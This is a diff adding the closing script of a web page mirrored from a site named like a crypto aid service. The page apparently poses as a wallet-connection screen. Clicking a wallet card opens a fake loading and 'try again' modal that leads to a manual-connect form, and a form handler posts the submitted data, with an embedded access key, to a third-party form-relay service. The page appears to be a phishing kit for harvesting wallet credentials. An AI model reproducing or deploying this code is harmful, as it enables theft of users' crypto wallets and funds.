+    modalFormBlock.style.display = 'block';
+  }
+
+  tryAgainBtn.addEventListener('click', startLoadingSequence);
+  connectManualBtn.addEventListener('click', () => {
+    showManualForm();
+  });
+
+  if (manualConnectForm) {
+    manualConnectForm.addEventListener('submit', event => {
+      event.preventDefault();
+      modalTitle.textContent = 'Manual Connection';
+      modalFormBlock.style.display = 'none';
+      modalError.style.display = 'none';
+      modalActions.style.display = 'none';
+      loadingHeading.style.display = 'none';
+      loadingSmall.style.display = 'none';
+      progressBar.style.display = 'none';
+      const successMessage = document.createElement('div');
+      successMessage.textContent = 'Manual connect submitted.';
+      successMessage.style.marginTop = '18px';
+      successMessage.style.padding = '14px 16px';
+      successMessage.style.borderRadius = '14px';
+      successMessage.style.background = 'rgba(0, 128, 255, 0.08)';
+      successMessage.style.border = '1px solid rgba(0, 128, 255, 0.2)';
+      const existing = modal.querySelector('.manual-success');
+      if (!existing) {
+        successMessage.className = 'manual-success';
+        modal.querySelector('.modal-box').appendChild(successMessage);
+      }
+    });
+  }
+
+  document.querySelectorAll('[id="Wcon"]').forEach(card => {
+    card.style.cursor = 'pointer';
+    card.addEventListener('click', () => {
+      const svgContainer = card.querySelector('.svg-container');
+      const titleElement = card.querySelector('h4, h3');
+      const titleText = titleElement ? titleElement.textContent.trim() : 'Wallet';
+
+      if (svgContainer) {
+        const logoNode = svgContainer.querySelector('svg, img');
+        if (logoNode) {
+          openModal(logoNode, titleText);
+        } else {
+          openModal(svgContainer, titleText);
+        }
+      }
+    });
+  });
+
+  modal.addEventListener('click', event => {
+    if (event.target === modal) {
+      closeModal();
+    }
+  });
+
+//  form submission handling
+  const form = document.getElementById('form');
+const submitBtn = form.querySelector('button[type="submit"]');
+
+form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    const formData = new FormData(form);
+    formData.append("access_key", "6594f654-d79e-42ca-a1ca-5aae635d153e");
+
+    const originalText = submitBtn.textContent;
+
+    submitBtn.textContent = "Sending...";
+    submitBtn.disabled = true;
+
+    try {
+        const response = await fetch("https://api.web3forms.com/submit", {
+            method: "POST",
+            body: formData
+        });
+
+        const data = await response.json();
+
+        if (response.ok) {
+            alert("Success! Your message has been sent.");
+            form.reset();
+        } else {
+            alert("Error: " + data.message);
+        }
+
+    } catch (error) {
+        alert("Something went wrong. Please try again.");
+    } finally {
+        submitBtn.textContent = originalText;
+        submitBtn.disabled = false;
+    }
+});
+</script>
+
+<script src="chat.js"></script>
+</body>
+
+<!-- Mirrored from bg-invest.github.io/crypto.Aid.com/wallets.html by HTTrack Website Copier/3.x [XR&CO'2014], Sat, 30 May 2026 14:42:36 GMT -->
+</html>
